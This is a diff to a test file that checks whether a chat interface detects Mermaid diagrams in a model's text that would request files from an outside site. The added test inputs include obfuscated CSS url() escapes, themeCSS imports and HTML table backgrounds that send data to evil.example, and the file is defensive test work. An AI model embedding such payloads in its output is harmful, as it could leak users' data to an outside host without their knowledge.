@@ -45,6 +45,8 @@ describe('a picture of another site in a model’s text', () => {
     expect(requested()).toEqual([]);
     expect(screen.getByTitle(first)).toBeInTheDocument();
 
+    expect(screen.getByText('“chart”')).toBeInTheDocument();
+
     fireEvent.click(screen.getAllByRole('button')[0]);
 
     expect(requested()).toEqual([first]);
@@ -116,6 +118,14 @@ describe('a diagram that would request a file', () => {
     'flowchart TD\n A-->B\n style A fill:u\\72l(https://evil.example/i.png)',
     '%%{init: {"themeCSS": "@import \'https://evil.example/c.css\';"}}%%\nflowchart TD\n A',
     'sequenceDiagram\n participant A\n properties A: {"icon": "https://evil.example/i.png"}',
+    '%%{init: {"htmlLabels": true}}%%\nflowchart TD\n A["<table background=\'https://evil.example/?d=X\'><tr><td>a</td></tr></table>"]',
+    "---\nconfig:\n  themeCSS: '& { background-image: \\75\trl(https://evil.example/?d=X) }'\n---\nflowchart TD\n A",
+    'flowchart TD\n A-->B\n style A fill:\\75\trl(https://evil.example/?d=X)',
+    'flowchart TD\n A["<table background=//evil.example/x>"]',
+    '%%{init: {"fontFamily": "x"}}%%\nflowchart TD\n A',
+    '%%{ wrap }%%\nsequenceDiagram\n A->>B: x',
+    '---\nconfig: {securityLevel: loose}\n---\nflowchart TD\n A',
+    '%%{init: {"themeVariables": {"primaryColor": "red;} a{x:y"}}}%%\nflowchart TD\n A',
   ])('is held: %s', (source) => {
     expect(diagramReach(source)).not.toBeNull();
   });
@@ -124,6 +134,14 @@ describe('a diagram that would request a file', () => {
     expect(
       diagramReach('flowchart TD\n A["a<br/>b"] --> B\n click A "https://example.com/x"'),
     ).toBeNull();
+  });
+
+  it.each([
+    'classDiagram\n class A {\n  <<interface>>\n }\n A <|-- B',
+    '---\ntitle: Plan\nconfig:\n  theme: forest\n  flowchart:\n    curve: basis\n    nodeSpacing: 40\n  themeVariables:\n    primaryColor: "#ffcc00"\n---\nflowchart LR\n A["<b>x</b><br />y"] <--> B',
+    "%%{init: {'theme': 'dark', 'sequence': {}}}%%\nsequenceDiagram\n A<<->>B: x",
+  ])('draws by itself: %s', (source) => {
+    expect(diagramReach(source)).toBeNull();
   });
 
   it('shows the addresses and waits for the press', () => {
